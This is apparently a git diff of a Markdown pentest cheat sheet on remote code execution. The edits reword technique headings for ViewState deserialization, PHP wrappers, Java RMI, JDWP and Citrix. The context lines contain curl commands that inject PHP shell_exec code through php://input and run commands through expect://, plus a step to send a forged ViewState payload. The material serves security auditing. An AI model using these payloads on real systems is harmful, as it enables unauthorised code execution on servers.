@@ -30,11 +30,11 @@
 - [Technique 2 - RCE using a Jenkins web-based groovy script console](#Technique-2-RCE-using-a-Jenkins-web-based-groovy-script-console)
 - [Technique 3 - RCE using a Liferay CMS web-based groovy script console](#Technique-3-RCE-using-a-Liferay-CMS-web-based-groovy-script-console)
 - [Technique 4 - RCE using native functionalities in SAS software](#Technique-4-RCE-using-native-functionalities-in-SAS-software)
-- [Technique 5 - RCE by exploiting ASP.NET ViewState deserialization in .NET Web applications](#Technique-5-RCE-by-exploiting-ASPNET-ViewState-deserialization-in-NET-Web-applications)
-- [Technique - - RCE by exploiting PHP wrappers in PHP Web applications](#Technique-6-RCE-by-exploiting-PHP-wrappers-in-PHP-Web-applications)
-- [Technique 7 - RCE by exploiting insecure Java Remote Method Invocation APIs (Java RMI)](#Technique-7-RCE-by-exploiting-insecure-Java-Remote-Method-Invocation-APIs-Java-RMI)
-- [Technique 8 - RCE by exploiting an open Java Debug Wire Protocol (JDWP) interface](#Technique-8-RCE-by-exploiting-an-open-Java-Debug-Wire-Protocol-JDWP-interface)
-- [Technique 9 - RCE by exploiting insufficient hardening on Citrix Virtual Apps (CVA portal)](#Technique-9-RCE-by-exploiting-insufficient-hardening-on-Citrix-Virtual-Apps-CVA-portal)
+- [Technique 5 - RCE through exploitation of ASP.NET ViewState deserialization in .NET Web applications](#Technique-5-RCE-through-exploitation-of-ASPNET-ViewState-deserialization-in-NET-Web-applications)
+- [Technique - - RCE through exploitation of PHP wrappers in PHP Web applications](#Technique-6-RCE-through-exploitation-of-PHP-wrappers-in-PHP-Web-applications)
+- [Technique 7 - RCE through exploitation of insecure Java Remote Method Invocation APIs (Java RMI)](#Technique-7-RCE-through-exploitation-of-insecure-Java-Remote-Method-Invocation-APIs-Java-RMI)
+- [Technique 8 - RCE through exploitation of an open Java Debug Wire Protocol (JDWP) interface](#Technique-8-RCE-through-exploitation-of-an-open-Java-Debug-Wire-Protocol-JDWP-interface)
+- [Technique 9 - RCE through exploitation of an insufficiently hardened Citrix Virtual Apps portal](#Technique-9-RCE-through-exploitation-of-an-insufficiently-hardened-Citrix-Virtual-Apps-portal)
 
 #### III. List of common paths for the DocumentRoot directory (Web root directory) [LINK](#III-List-of-common-paths-for-the-DocumentRoot-directory-Web-root-directory)
 #### IV. Usefull Github links for Webshells [LINK](#IV-Usefull-Github-links-for-Webshells)
@@ -694,7 +694,7 @@ Note that SAS server security policies must permit the relevant functionality. O
 ```
 
 
-#### Technique 5. RCE by exploiting ASP.NET ViewState deserialization in .NET Web applications
+#### Technique 5. RCE through exploitation of ASP.NET ViewState deserialization in .NET Web applications
 <i/>Note: It is generally possible to run code on a web server where a valid ViewState can be forged. This can be done if the MAC validation feature has been disabled or by knowing the validation and/or decryption keys and its algorithm used by the .NET Framework.</i>
 <i/>Usefull links: https://notsosecure.com/exploiting-viewstate-deserialization-using-blacklist3r-and-ysoserial-net and https://soroush.me/blog/2019/04/exploiting-deserialisation-in-asp-net-via-viewstate/</i>
 ```
@@ -753,7 +753,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 
 ➤ Step 5. Send an HTTP POST request with the generated "_ViewState=<signed-encrypted-payload-generated-with-yoserial>" to a Web page of the target Website to execute arbitrary OS command on the underlying Windows server
 ```
-#### Technique 6. RCE by exploiting PHP wrappers in PHP Web applications
+#### Technique 6. RCE through exploitation of PHP wrappers in PHP Web applications
 ```
 ➤ Example 1 - Wrapper 'data://'
   -----------------------------
@@ -770,14 +770,14 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
            - curl -X POST --data "<?php echo shell_exec('whoami'); ?>" "https://example.com/index.php?page=php://input%00" -k -v
            - curl -X POST --data "<?php echo shell_exec('whoami'); ?>" "https://example.com/index.php?parameter=php://input"
 
-➤ Example 3 - Wrapper php://expect
+➤ Example 3 - Wrapper expect://
   --------------------------------
    + Requirement: The expect wrapper doesn't required the allow_url_include configuration, the expect extension is required instead.
    + Examples:
            - curl --user-agent "AUDIT" "https://example.com/index.php?page=expect://whoami"
            - curl --user-agent "AUDIT" "https://example.com/?parameter=expect://whoami"
 ```
-#### Technique 7. RCE by exploiting insecure Java Remote Method Invocation APIs (Java RMI)
+#### Technique 7. RCE through exploitation of insecure Java Remote Method Invocation APIs (Java RMI)
 <i/>Note: Insecure configuration of the Java RMI APIs used by multiple Java products could lead to unauthenticated remote code execution (RCE). Usefull links: https://book.hacktricks.xyz/network-services-pentesting/1099-pentesting-java-rmi and https://swisskyrepo.github.io/PayloadsAllTheThings/Java%20RMI/</i>
 ```
 ➤ Step 1. Identify JAVA RMI APIs that are exposed on the Internet or on the internal network of the company that you are auditing.
@@ -952,7 +952,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 	     # configure also the payload if needed
 	     run
 ```
-#### Technique 8. RCE by exploiting an open Java Debug Wire Protocol (JDWP) interface
+#### Technique 8. RCE through exploitation of an open Java Debug Wire Protocol (JDWP) interface
 <i/>Note: The Java Debug Wire Protocol lacks of authentication and encryption mechanisms.</i>
 ```
 ➤ Step 1. Use the NMAP port scanner to discover a Java Debug Wire Protocol (JDWP) interface exposed on your target network.
@@ -991,7 +991,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 	     |_
 
 ```
-#### Technique 9. RCE by exploiting insufficient hardening on Citrix Virtual Apps (CVA portal)
+#### Technique 9. RCE through exploitation of an insufficiently hardened Citrix Virtual Apps portal
 
 <i/>There are multiple ways to bypass Citrix restrictions and execute OS commands if a Citrix Virtual Apps portal is not properly hardened.
 Very often Citrix portals publish at least Web browser(s) software and MS Office software.</i>
